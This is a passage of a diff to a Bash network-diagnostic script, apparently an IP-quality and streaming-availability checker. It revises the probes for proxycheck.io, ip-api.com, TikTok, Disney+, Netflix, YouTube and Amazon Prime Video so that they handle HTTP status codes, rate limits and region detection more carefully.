-        "ctype=" + (if .risk.is_datacenter == true then "hosting" elif .risk.is_mobile == true then "mobile" else "isp" end)
+        "ctype=" + (
+            if (.risk | type) != "object" then ""
+            elif .risk.is_datacenter == true then "hosting"
+            elif .risk.is_mobile == true then "mobile"
+            elif (.risk.is_vpn == true or .risk.is_proxy == true or .risk.is_tor == true) then "proxy"
+            elif .risk.is_datacenter == false then "isp"
+            else "" end
+        )
     ' <<<"$resp" >"$out"
+}
+
+_extract_proxycheck_score() {
+    local target_ip="$1" payload="$2"
+    [[ -n "$payload" ]] || return 0
+    jq -e '.status == "ok" or .status == "warning"' >/dev/null 2>&1 <<<"$payload" || return 0
+    local target_c cand_k cand_v sc=""
+    target_c=$(canon_ip "$target_ip")
+    [[ -n "$target_c" ]] || return 0
+    while IFS=$'\t' read -r cand_k cand_v; do
+        [[ -z "$cand_k" ]] && continue
+        if [[ "$(canon_ip "$cand_k")" == "$target_c" ]]; then
+            sc=$(norm_risk_score "$cand_v")
+            break
+        fi
+    done < <(
+        jq -r '
+            to_entries[]
+            | select(.key != "status" and .key != "query_time" and .key != "message" and .key != "node" and (.value | type == "object"))
+            | [.key, ((.value.detections.risk // .value.risk) // "" | tostring)]
+            | @tsv
+        ' <<<"$payload" 2>/dev/null || true
+    )
+    [[ -n "$sc" ]] && printf '%s' "$sc" || true
+}
+
+probe_db_proxycheck() {
+    local stack="$1" ip="$2" out="$3"
+    local resp="" sc=""
+    resp=$(curl_s "$stack" "https://proxycheck.io/v3/${ip}" -fsS --max-time 7 -A "$UA_CHROME" 2>/dev/null || true)
+    sc=$(_extract_proxycheck_score "$ip" "$resp")
+    if [[ -z "$sc" ]]; then
+        resp=$(curl_aux -fsS --max-time 7 -A "$UA_CHROME" "https://proxycheck.io/v3/${ip}")
+        sc=$(_extract_proxycheck_score "$ip" "$resp")
+    fi
+    if [[ -z "$sc" ]]; then
+        resp=$(curl_s "$stack" "https://proxycheck.io/v2/${ip}?vpn=3&asn=1&risk=2" -fsS --max-time 6 -A "$UA_CHROME" 2>/dev/null || true)
+        sc=$(_extract_proxycheck_score "$ip" "$resp")
+    fi
+    if [[ -z "$sc" ]]; then
+        resp=$(curl_aux -fsS --max-time 6 -A "$UA_CHROME" "https://proxycheck.io/v2/${ip}?vpn=3&asn=1&risk=2")
+        sc=$(_extract_proxycheck_score "$ip" "$resp")
+    fi
+    [[ -n "$sc" ]] && printf 'score=%s\n' "$sc" >"$out"
+    return 0
 }
 
 probe_db_ipapi_com() {
@@ -9158,6 +12962,11 @@ probe_db_ipapi_com() {
     local resp
     resp=$(curl_aux -fsS --max-time 6 "http://ip-api.com/json/${ip}?fields=66846719")
     if [[ -z "$resp" ]] || ! jq -e '.status == "success"' >/dev/null 2>&1 <<<"$resp"; then
+        return 0
+    fi
+    local r_ip
+    r_ip=$(jq -r '.query // empty' <<<"$resp")
+    if [[ -n "$r_ip" ]] && ! same_canonical_ip "$r_ip" "$ip"; then
         return 0
     fi
     jq -r '
@@ -9171,10 +12980,17 @@ probe_db_ipapi_com() {
         "lon=" + b(.lon),
         "tz=" + s(.timezone),
         "ptr=" + (.reverse // ""),
+        "ptr_checked=" + (if has("reverse") then "1" else "" end),
         "proxy=" + b(.proxy),
         "srv=" + b(.hosting),
         "mobile=" + b(.mobile),
-        "utype=" + (if .hosting == true then "hosting" elif .mobile == true then "mobile" else "isp" end)
+        "utype=" + (
+            if .hosting == true then "hosting"
+            elif .proxy == true then "proxy"
+            elif .mobile == true then "mobile"
+            elif (.hosting == false and .proxy == false and .mobile == false) then "isp"
+            else "" end
+        )
     ' <<<"$resp" >"$out"
 }
 
@@ -9191,45 +13007,104 @@ write_media_res() {
 probe_media_tiktok() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "tiktok.com")
-    local body reg
-    body=$(curl_s "$stack" "https://www.tiktok.com/" -fsSL --max-time 10 -A "$UA_CHROME" 2>/dev/null || true)
-    [[ "$body" == *"Please wait..."* || -z "$body" ]] && \
-        body=$(curl_s "$stack" "https://www.tiktok.com/explore" -fsSL --max-time 10 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
+    mth=$(check_dns_unlock_method "tiktok.com" "$stack")
+    local resp meta code="" body reg="" rc=0
+    resp=$(curl_s "$stack" "https://www.tiktok.com/" -sSL --max-time 10 -A "$UA_CHROME" \
+        -w "\n_META_:%{http_code}" 2>/dev/null) || rc=$?
+    meta=$(printf '%s\n' "$resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    code="${meta#_META_:}"
+    body=$(printf '%s' "$resp" | sed '/^_META_:/d')
+    if ((rc == 28 || rc == 18)); then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+
+    if [[ "$body" == *"Please wait..."* || -z "$body" || "$code" == "000" ]]; then
+        rc=0
+        resp=$(curl_s "$stack" "https://www.tiktok.com/explore" -sSL --max-time 10 -A "$UA_CHROME" \
+            -w "\n_META_:%{http_code}" 2>/dev/null) || rc=$?
+        meta=$(printf '%s\n' "$resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+        code="${meta#_META_:}"
+        body=$(printf '%s' "$resp" | sed '/^_META_:/d')
+    fi
+
+    if [[ -z "$code" || "$code" == "000" || $rc -eq 28 || $rc -eq 18 ]]; then
+        [[ "$stack" == "6" && ( -z "$code" || "$code" == "000" ) && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$code" == "429" ]]; then
+        write_media_res "$out" "limited" "" "$mth"
+        return
+    fi
+    if [[ "$code" =~ ^5[0-9]{2}$ ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$code" == "403" || "$code" == "451" ]]; then
         write_media_res "$out" "no" "" ""
         return
     fi
-    reg=$(printf '%s' "$body" | grep -oE '"region":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4)
-    if [[ -n "$reg" ]]; then
-        write_media_res "$out" "yes" "$reg" "$mth"
+    if [[ "$code" == "200" ]]; then
+        reg=$(printf '%s' "$body" | grep -oE '"region":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4 || true)
+        if [[ -n "$reg" ]]; then
+            write_media_res "$out" "yes" "$reg" "$mth"
+            return
+        fi
+    elif [[ "$code" != "200" ]]; then
+        write_media_res "$out" "bad" "" ""
         return
     fi
-    body=$(curl_s "$stack" "https://www.tiktok.com/" -fsSL --compressed --max-time 10 -A "$UA_CHROME" \
-        -H "Accept-Language: en" 2>/dev/null || true)
-    reg=$(printf '%s' "$body" | grep -oE '"region":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4)
-    if [[ -n "$reg" ]]; then
+    rc=0
+    resp=$(curl_s "$stack" "https://www.tiktok.com/" -sSL --compressed --max-time 10 -A "$UA_CHROME" \
+        -H "Accept-Language: en" -w "\n_META_:%{http_code}" 2>/dev/null) || rc=$?
+    meta=$(printf '%s\n' "$resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    code="${meta#_META_:}"
+    body=$(printf '%s' "$resp" | sed '/^_META_:/d')
+    if ((rc == 28 || rc == 18)); then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    reg=""
+    [[ "$code" == "200" ]] && reg=$(printf '%s' "$body" | grep -oE '"region":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4 || true)
+    if [[ "$code" == "200" && -n "$reg" ]]; then
         write_media_res "$out" "idc" "$reg" "$mth"
-    else
+    elif [[ "$code" == "403" || "$code" == "451" ]]; then
         write_media_res "$out" "no" "" ""
+    elif [[ "$code" == "429" ]]; then
+        write_media_res "$out" "limited" "" "$mth"
+    elif [[ "$code" == "200" ]] && [[ "${body,,}" == *"access denied"* || "${body,,}" == *"not available in your country"* || "${body,,}" == *"not available in your region"* ]]; then
+        write_media_res "$out" "no" "" ""
+    else
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_media_disney() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "disneyplus.com")
+    mth=$(check_dns_unlock_method "disneyplus.com" "$stack")
     local auth="Bearer ZGlzbmV5JmJyb3dzZXImMS4wLjA.Cu56AgSfBTDag5NiRA81oLHkDZfu5L3CKadnefEAY84"
-    local dev_resp assertion
-    dev_resp=$(curl_s "$stack" "https://disney.api.edge.bamgrid.com/devices" -fsS --max-time 10 \
+    local dev_raw dev_code="" dev_resp assertion rc=0
+    dev_raw=$(curl_s "$stack" "https://disney.api.edge.bamgrid.com/devices" -sS --max-time 10 \
         -A "$UA_CHROME" -X POST -H "authorization: $auth" \
         -H "content-type: application/json; charset=UTF-8" \
-        -d '{"deviceFamily":"browser","applicationRuntime":"chrome","deviceProfile":"windows","attributes":{}}' 2>/dev/null || true)
-    if [[ -z "$dev_resp" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+        -d '{"deviceFamily":"browser","applicationRuntime":"chrome","deviceProfile":"windows","attributes":{}}' \
+        -w "\n_CODE_:%{http_code}" 2>/dev/null) || rc=$?
+    dev_code=$(printf '%s\n' "$dev_raw" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+    dev_resp=$(printf '%s' "$dev_raw" | sed '/^_CODE_:/d')
+    if [[ -z "$dev_code" || "$dev_code" == "000" || $rc -eq 28 || $rc -eq 18 ]]; then
+        [[ "$stack" == "6" && ( -z "$dev_code" || "$dev_code" == "000" ) && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
         return
     fi
-    if [[ "$dev_resp" == *"403 ERROR"* ]]; then
+    if [[ "$dev_code" == "429" ]]; then
+        write_media_res "$out" "limited" "" "$mth"
+        return
+    fi
+    if [[ "$dev_code" =~ ^5[0-9]{2}$ ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$dev_code" == "403" || "$dev_code" == "451" || "$dev_resp" == *"403 ERROR"* || "$dev_resp" == *"forbidden-location"* ]]; then
         write_media_res "$out" "no" "" ""
         return
     fi
@@ -9239,108 +13114,285 @@ probe_media_disney() {
         return
     fi
     local tok_body="grant_type=urn%3Aietf%3Aparams%3Aoauth%3Agrant-type%3Atoken-exchange&latitude=0&longitude=0&platform=browser&subject_token=${assertion}&subject_token_type=urn%3Abamtech%3Aparams%3Aoauth%3Atoken-type%3Adevice"
-    local tok_resp
-    tok_resp=$(curl_s "$stack" "https://disney.api.edge.bamgrid.com/token" -sS --max-time 10 \
-        -A "$UA_CHROME" -X POST -H "authorization: $auth" -d "$tok_body" 2>/dev/null || true)
-    if [[ "$tok_resp" == *"forbidden-location"* || "$tok_resp" == *"403 ERROR"* ]]; then
+    local tok_raw tok_code="" tok_resp tok_rc=0
+    tok_raw=$(curl_s "$stack" "https://disney.api.edge.bamgrid.com/token" -sS --max-time 10 \
+        -A "$UA_CHROME" -X POST -H "authorization: $auth" -d "$tok_body" \
+        -w "\n_CODE_:%{http_code}" 2>/dev/null) || tok_rc=$?
+    tok_code=$(printf '%s\n' "$tok_raw" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+    tok_resp=$(printf '%s' "$tok_raw" | sed '/^_CODE_:/d')
+    if [[ "$tok_code" == "429" && $tok_rc -ne 28 && $tok_rc -ne 18 ]]; then
+        write_media_res "$out" "limited" "" "$mth"
+        return
+    fi
+    if [[ -z "$tok_code" || "$tok_code" == "000" || "$tok_code" =~ ^5[0-9]{2}$ || $tok_rc -eq 28 || $tok_rc -eq 18 ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$tok_code" == "403" || "$tok_code" == "451" || "$tok_resp" == *"forbidden-location"* || "$tok_resp" == *"403 ERROR"* ]]; then
         write_media_res "$out" "no" "" ""
         return
     fi
     local refresh_tok
     refresh_tok=$(jq -r '.refresh_token // empty' <<<"$tok_resp" 2>/dev/null || true)
     if [[ -z "$refresh_tok" ]]; then
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
         return
     fi
     local gql_payload
     gql_payload=$(printf '{"query":"mutation refreshToken($input: RefreshTokenInput!) { refreshToken(refreshToken: $input) { activeSession { sessionId } } }","variables":{"input":{"refreshToken":"%s"}}}' "$refresh_tok")
-    local gql_resp
-    gql_resp=$(curl_s "$stack" "https://disney.api.edge.bamgrid.com/graph/v1/device/graphql" -sSL --max-time 10 \
+    local gql_raw gql_code="" gql_resp gql_rc=0
+    gql_raw=$(curl_s "$stack" "https://disney.api.edge.bamgrid.com/graph/v1/device/graphql" -sSL --max-time 10 \
         -A "$UA_CHROME" -X POST \
         -H "authorization: ZGlzbmV5JmJyb3dzZXImMS4wLjA.Cu56AgSfBTDag5NiRA81oLHkDZfu5L3CKadnefEAY84" \
         -H "content-type: application/json" \
-        -d "$gql_payload" 2>/dev/null || true)
+        -d "$gql_payload" -w "\n_CODE_:%{http_code}" 2>/dev/null) || gql_rc=$?
+    gql_code=$(printf '%s\n' "$gql_raw" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+    gql_resp=$(printf '%s' "$gql_raw" | sed '/^_CODE_:/d')
+    if [[ -z "$gql_code" || "$gql_code" == "000" || "$gql_code" =~ ^5[0-9]{2}$ || $gql_rc -eq 28 || $gql_rc -eq 18 ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$gql_code" == "429" ]]; then
+        write_media_res "$out" "limited" "" "$mth"
+        return
+    fi
+    if [[ "$gql_code" == "403" || "$gql_code" == "451" || "$gql_resp" == *"forbidden-location"* ]]; then
+        write_media_res "$out" "no" "" ""
+        return
+    fi
+    if [[ "$gql_code" != "200" ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
     local reg sup
     reg=$(jq -r '.extensions.sdk.session.location.countryCode // empty' <<<"$gql_resp" 2>/dev/null || true)
     sup=$(jq -r 'if .extensions.sdk.session.inSupportedLocation == null then "" else (.extensions.sdk.session.inSupportedLocation|tostring) end' <<<"$gql_resp" 2>/dev/null || true)
     local eff_url
     eff_url=$(curl_s "$stack" "https://www.disneyplus.com/" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{url_effective}' 2>/dev/null || true)
 
-    if [[ "$reg" == "JP" ]]; then
-        write_media_res "$out" "yes" "JP" "$mth"
-    elif [[ -n "$reg" && "$eff_url" == *"unavailable"* ]]; then
+    if [[ -n "$reg" && "$eff_url" == *"unavailable"* ]]; then
         write_media_res "$out" "no" "$reg" ""
+    elif [[ "$reg" == "JP" && "$sup" == "true" ]]; then
+        write_media_res "$out" "yes" "JP" "$mth"
     elif [[ -n "$reg" && "$sup" == "true" ]]; then
         write_media_res "$out" "yes" "$reg" "$mth"
     elif [[ -n "$reg" && "$sup" == "false" ]]; then
         write_media_res "$out" "pending" "$reg" "$mth"
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
+    fi
+}
+
+# Pure 3-state classifier for Netflix Original + Non-Original title responses (status|region|method|detail)
+# Never defaults 000/5xx/captive-portal responses to unlocked US; requires positive HTTP 200 Netflix DOM evidence.
+classify_netflix_probe() {
+    local stack="$1" mth="$2" c1="${3:-000}" u1="$4" b1="$5" c2="${6:-000}" u2="$7" b2="$8" rc1="${9:-0}" rc2="${10:-0}"
+
+    ((rc1 == 28 || rc1 == 18)) && c1="000"
+    ((rc2 == 28 || rc2 == 18)) && c2="000"
+    if [[ ( -z "$c1" || "$c1" == "000" ) && ( -z "$c2" || "$c2" == "000" ) ]]; then
+        if [[ "$stack" == "6" && ( $rc1 -eq 6 || $rc1 -eq 7 || $rc1 -eq 0 ) && ( $rc2 -eq 6 || $rc2 -eq 7 || $rc2 -eq 0 ) ]]; then
+            printf 'noipv6|||http_000\n'
+        else
+            printf 'bad|||http_000\n'
+        fi
+        return 0
+    fi
+
+    # Extract region from Netflix JSON context or localized redirect path (/gb/title/..., /jp-en/title/...)
+    local reg=""
+    reg=$(printf '%s\n%s' "$b2" "$b1" | sed -n 's/.*"id":"\([A-Za-z]\{2\}\)"[^}]*"countryName".*/\1/p' | head -n 1)
+    if [[ -z "$reg" ]]; then
+        reg=$(printf '%s\n%s' "$b2" "$b1" | grep -oE '"country"[[:space:]]*:[[:space:]]*"[A-Za-z]{2}"' | head -n 1 | grep -oE '[A-Za-z]{2}"$' | tr -d '"' || true)
+    fi
+    if [[ -z "$reg" ]]; then
+        local cand_u
+        for cand_u in "$u2" "$u1"; do
+            if [[ "${cand_u,,}" =~ ^https?://(www\.)?netflix\.com/([a-z]{2})(-[a-z]+)?(/|$) ]]; then
+                reg="${BASH_REMATCH[2]}"
+                break
+            fi
+        done
+    fi
+    reg="${reg^^}"
+    [[ "$reg" =~ ^(XX|ZZ|EU|AP)$ ]] && reg=""
+
+    _nf_single_state() {
+        local c="$1" u="$2" b="$3"
+        [[ -z "$c" || "$c" == "000" ]] && { printf 'err'; return; }
+        local ul="${u,,}" bl="${b,,}"
+        if [[ -n "$u" ]] && ! [[ "$ul" =~ ^https?://([^/?#]+\.)?netflix\.com([/:?#]|$) ]]; then
+            printf 'err'; return
+        fi
+        [[ "$c" == "429" ]] && { printf 'limited'; return; }
+        [[ "$c" =~ ^5[0-9]{2}$ ]] && { printf 'err'; return; }
+        if [[ "$c" == "403" || "$c" == "451" || "$ul" == *"notavailable"* || "$b" == *"NSEZ-403"* ]]; then
+            printf 'hard_block'; return
+        fi
+        if [[ "$ul" =~ ^https?://([^/?#]+\.)?netflix\.com/([a-z]{2}(-[a-z]+)?/)?(login|signin)([/?#]|$) ]] || \
+           [[ "$bl" == *'data-uia="login-page'* || "$bl" == *'data-uia="login-form'* || "$bl" == *'name="userloginid"'* || "$bl" == *'id="id_userloginid"'* ]]; then
+            printf 'login'; return
+        fi
+        if [[ "$c" == "404" || "$b" == *"Oh no!"* || "$b" == *"Not Available"* || "$bl" == *"not available to watch"* || "$b" == *"page-404"* || "$b" == *"error-page"* ]]; then
+            if [[ "$b" == *"netflix"* || "$b" == *"Netflix"* || "$b" == *"nsExp"* ]]; then
+                printf 'title_miss'
+            else
+                printf 'err'
+            fi
+            return
+        fi
+        if [[ "$c" == "200" ]]; then
+            if [[ -n "$u" ]] && ! [[ "$ul" =~ /(title|watch)/[0-9]+ ]]; then
+                printf 'err'; return
+            fi
+            if [[ "$b" == *"nsExp"* || "$b" == *"reactContext"* || "$b" == *"netflix.com/watch"* || \
+                  "$b" == *'"videoId"'* || "$b" == *'"titleId"'* || "$b" == *"Watch "* ]]; then
+                printf 'ok'; return
+            fi
+        fi
+        printf 'err'
+    }
+
+    local s1 s2
+    s1=$(_nf_single_state "$c1" "$u1" "$b1")
+    s2=$(_nf_single_state "$c2" "$u2" "$b2")
+
+    if [[ "$s2" == "ok" ]]; then
+        printf 'yes|%s|%s|http_200\n' "$reg" "$mth"
+    elif [[ "$s1" == "ok" && ( "$s2" == "title_miss" || "$s2" == "hard_block" ) ]]; then
+        printf 'org|%s|%s|originals_only\n' "$reg" "$mth"
+    elif [[ "$s1" == "ok" && "$s2" == "limited" ]]; then
+        printf 'limited|%s|%s|http_429\n' "$reg" "$mth"
+    elif [[ "$s1" == "ok" && ( "$s2" == "err" || "$s2" == "login" ) ]]; then
+        printf 'bad|%s||lic_probe_err\n' "$reg"
+    elif [[ "$s1" == "title_miss" && "$s2" == "title_miss" ]]; then
+        [[ "$reg" == "CN" ]] && printf 'cn|CN||catalog_miss\n' || printf 'no|%s||catalog_miss\n' "$reg"
+    elif [[ "$s1" == "login" || "$s2" == "login" ]]; then
+        printf 'bad|%s||login_redirect\n' "$reg"
+    elif [[ "$s1" == "limited" || "$s2" == "limited" ]]; then
+        printf 'limited|%s||http_429\n' "$reg"
+    elif [[ "$s1" == "hard_block" || "$s2" == "hard_block" ]]; then
+        [[ "$reg" == "CN" ]] && printf 'cn|CN||blocked\n' || printf 'no|%s||blocked\n' "$reg"
+    else
+        printf 'bad|%s||http_%s_%s\n' "$reg" "${c1:-000}" "${c2:-000}"
     fi
 }
 
 probe_media_netflix() {
     local stack="$1" out="$2"
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.netflix.com")" ]]; then
+        write_media_res "$out" "noipv6" "" "" "no_aaaa"
+        return 0
+    fi
     local mth
-    mth=$(check_dns_unlock_method "www.netflix.com")
-    local r1 r2
-    r1=$(curl_s "$stack" "https://www.netflix.com/title/81280792" -sL --max-time 10 -A "$UA_CHROME" -w "\n_URL_:%{url_effective}" 2>/dev/null || true)
-    r2=$(curl_s "$stack" "https://www.netflix.com/title/70143836" -sL --max-time 10 -A "$UA_CHROME" -w "\n_URL_:%{url_effective}" 2>/dev/null || true)
-    if [[ -z "$r1" && -z "$r2" ]]; then
-        write_media_res "$out" "bad" "" ""
-        return
-    fi
-    local reg
-    reg=$(printf '%s' "$r2" | sed -n 's/.*"id":"\([A-Za-z-]*\)".*"countryName".*/\1/p' | head -n 1)
-    [[ -z "$reg" ]] && reg=$(printf '%s' "$r1" | sed -n 's/.*"id":"\([A-Za-z-]*\)".*"countryName".*/\1/p' | head -n 1)
-    if [[ -z "$reg" ]]; then
-        reg=$(printf '%s\n%s' "$r1" "$r2" | sed -n 's|.*_URL_:https://www\.netflix\.com/\([a-z][a-z]\)\([-/].*\)\?$|\1|p' | head -n 1)
-    fi
-    reg="${reg^^}"
-    [[ "$reg" == "TITLE" ]] && reg="US"
+    mth=$(check_dns_unlock_method "www.netflix.com" "$stack")
+    local f1="${out}.1" f2="${out}.2" rc1_f="${out}.rc1" rc2_f="${out}.rc2"
+    (
+        local rc=0
+        curl_s "$stack" "https://www.netflix.com/title/80057281" -sSL --compressed --max-time 10 \
+            -A "$UA_CHROME" -H "Accept-Language: en-US,en;q=0.9" \
+            -w "\n_META_:%{http_code}|%{url_effective}" >"$f1" 2>/dev/null || rc=$?
+        printf '%d' "$rc" >"$rc1_f"
+    ) &
+    (
+        local rc=0
+        curl_s "$stack" "https://www.netflix.com/title/70143836" -sSL --compressed --max-time 10 \
+            -A "$UA_CHROME" -H "Accept-Language: en-US,en;q=0.9" \
+            -w "\n_META_:%{http_code}|%{url_effective}" >"$f2" 2>/dev/null || rc=$?
+        printf '%d' "$rc" >"$rc2_f"
+    ) &
+    wait
 
-    local oh1=0 oh2=0
-    [[ "$r1" == *"Oh no!"* || "$r1" == *"Not Available"* ]] && oh1=1
-    [[ "$r2" == *"Oh no!"* || "$r2" == *"Not Available"* ]] && oh2=1
+    local raw1="" raw2="" m1="" m2="" c1="000" u1="" b1="" c2="000" u2="" b2="" rc1=0 rc2=0
+    [[ -f "$f1" ]] && raw1=$(cat "$f1")
+    [[ -f "$f2" ]] && raw2=$(cat "$f2")
+    [[ -f "$rc1_f" ]] && rc1=$(cat "$rc1_f")
+    [[ -f "$rc2_f" ]] && rc2=$(cat "$rc2_f")
+    rm -f "$f1" "$f2" "$rc1_f" "$rc2_f"
 
-    if [[ $oh1 -eq 1 && $oh2 -eq 1 ]]; then
-        if [[ "$r1" == *"nsExp"* || -n "$reg" ]]; then
-            write_media_res "$out" "org" "${reg:-US}" "$mth"
-        else
-            write_media_res "$out" "no" "" ""
+    m1=$(printf '%s\n' "$raw1" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    if [[ "$m1" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+        c1="${BASH_REMATCH[1]}"; u1="${BASH_REMATCH[2]}"
+    fi
+    b1=$(printf '%s' "$raw1" | sed '/^_META_:/d')
+
+    m2=$(printf '%s\n' "$raw2" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    if [[ "$m2" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+        c2="${BASH_REMATCH[1]}"; u2="${BASH_REMATCH[2]}"
+    fi
+    b2=$(printf '%s' "$raw2" | sed '/^_META_:/d')
+
+    # Retry licensed non-original title once if Original succeeded (200) while licensed title hit transient 000/5xx
+    if [[ "$c1" == "200" && ( "$c2" == "000" || "$c2" =~ ^5[0-9]{2}$ ) ]]; then
+        rc2=0
+        raw2=$(curl_s "$stack" "https://www.netflix.com/title/70143836" -sSL --compressed --max-time 8 \
+            -A "$UA_CHROME" -H "Accept-Language: en-US,en;q=0.9" \
+            -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc2=$?
+        m2=$(printf '%s\n' "$raw2" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+        if [[ "$m2" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+            c2="${BASH_REMATCH[1]}"; u2="${BASH_REMATCH[2]}"
         fi
-    elif [[ $oh1 -eq 0 || $oh2 -eq 0 ]]; then
-        write_media_res "$out" "yes" "${reg:-US}" "$mth"
-    else
-        write_media_res "$out" "no" "" ""
+        b2=$(printf '%s' "$raw2" | sed '/^_META_:/d')
     fi
+
+    local st="" reg="" out_mth="" det=""
+    IFS='|' read -r st reg out_mth det <<<"$(classify_netflix_probe "$stack" "$mth" "$c1" "$u1" "$b1" "$c2" "$u2" "$b2" "$rc1" "$rc2")"
+    write_media_res "$out" "$st" "$reg" "$out_mth" "$det"
 }
 
 probe_media_youtube() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "www.youtube.com")
-    local body
-    body=$(curl_s "$stack" "https://www.youtube.com/premium" -sSL --max-time 10 -A "$UA_CHROME" \
+    mth=$(check_dns_unlock_method "www.youtube.com" "$stack")
+    local yt_ck="CONSENT=YES+cb.20220301-11-p0.en+FX+700; SOCS=CAISHAgBEhJnd3NfMjAyNDA1MTUtMF9SQzIaAmVuIAEaBgiAo_2xBg"
+    local resp meta code="" url="" body rc=0
+    resp=$(curl_s "$stack" "https://www.youtube.com/premium" -sSL --max-time 10 -A "$UA_CHROME" \
         -H "Accept-Language: en-US,en;q=0.9" \
-        -b "CONSENT=YES+cb.20220301-11-p0.en+FX+700" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
+        -b "$yt_ck" -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc=$?
+    meta=$(printf '%s\n' "$resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    if [[ "$meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+        code="${BASH_REMATCH[1]}"
+        url="${BASH_REMATCH[2]}"
+    else
+        code="${meta#_META_:}"
+    fi
+    body=$(printf '%s' "$resp" | sed '/^_META_:/d')
+    if [[ -z "$code" || "$code" == "000" || -z "$body" || $rc -eq 28 || $rc -eq 18 ]]; then
+        [[ "$stack" == "6" && ( -z "$code" || "$code" == "000" ) && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$code" =~ ^5[0-9]{2}$ ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    local url_lc="${url,,}"
+    if [[ -n "$url_lc" ]] && ! [[ "$url_lc" =~ ^https?://([^/?#]+\.)?(youtube\.com|google\.com|google\.cn)([/:?#]|$) ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$url_lc" == *"accounts.google."* || "$url_lc" == *"/servicelogin"* ]] || \
+       grep -qiE '<title>[^<]*Sign in' <<<"$body"; then
         write_media_res "$out" "bad" "" ""
         return
     fi
 
-    if [[ "$body" == *"www.google.cn"* ]]; then
+    if [[ "$body" == *"www.google.cn"* || "$url_lc" == *"google.cn"* ]]; then
         write_media_res "$out" "cn" "CN" ""
         return
     fi
     local reg
-    reg=$(printf '%s' "$body" | grep -oE '"(INNERTUBE_CONTEXT_GL|contentRegion)":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4)
-    if [[ "$body" == *"google.com/sorry"* || "$body" == *"g-recaptcha"* ]]; then
+    reg=$(printf '%s' "$body" | grep -oE '"(INNERTUBE_CONTEXT_GL|contentRegion)":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4 || true)
+    if [[ "$url_lc" == *"google.com/sorry"* || "$body" == *"google.com/sorry"* || "$body" == *"g-recaptcha"* ]]; then
         write_media_res "$out" "captcha" "$reg" ""
-    elif [[ "$body" == *"Premium is not available in your country"* ]]; then
+    elif [[ "$code" == "429" ]]; then
+        write_media_res "$out" "limited" "$reg" ""
+    elif [[ "$code" == "200" && "$body" == *"Premium is not available in your country"* ]]; then
         write_media_res "$out" "noprem" "$reg" ""
-    elif [[ "$body" == *"ad-free"* || "$body" == *"YouTube Premium"* ]]; then
+    elif [[ "$code" == "200" ]] && [[ "$body" == *"ytInitialData"* || "$body" == *"INNERTUBE_API_KEY"* || "$body" == *"ad-free"* ]] && \
+         [[ "$body" == *"YouTube Premium"* || "$body" == *"ad-free"* ]]; then
         write_media_res "$out" "yes" "$reg" "$mth"
+    elif [[ "$code" == "403" || "$code" == "451" ]]; then
+        write_media_res "$out" "no" "$reg" ""
     else
         write_media_res "$out" "bad" "" ""
     fi
@@ -9350,10 +13402,10 @@ probe_media_youtube() {
 # Handles DVWebNode/Fogg ATVServiceRestricted roadblocks (/servicerestricted), legacy isServiceRestricted,
 # sanctioned/suspended territories, Amazon bot CAPTCHA / AWS WAF challenges, CloudFront 5xx, and off-site redirects.
 classify_amazon_pv_response() {
-    local stack="$1" mth="$2" code="${3:-000}" eff_url="$4" hdr_f="$5" body_f="$6"
+    local stack="$1" mth="$2" code="${3:-000}" eff_url="$4" hdr_f="$5" body_f="$6" rc="${7:-6}"
 
-    if [[ -z "$code" || "$code" == "000" ]]; then
